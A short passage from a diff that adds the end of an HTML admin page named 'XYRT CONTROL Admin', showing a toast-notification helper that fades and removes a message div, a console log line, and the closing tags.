+    div.textContent = msg;
+    document.body.appendChild(div);
+    setTimeout(() => { div.style.opacity = '0'; setTimeout(() => div.remove(), 300); }, 3000);
+  }
+
+  console.log('☠️ XYRT CONTROL Admin loaded');
+</script>
+</body>
+</html>
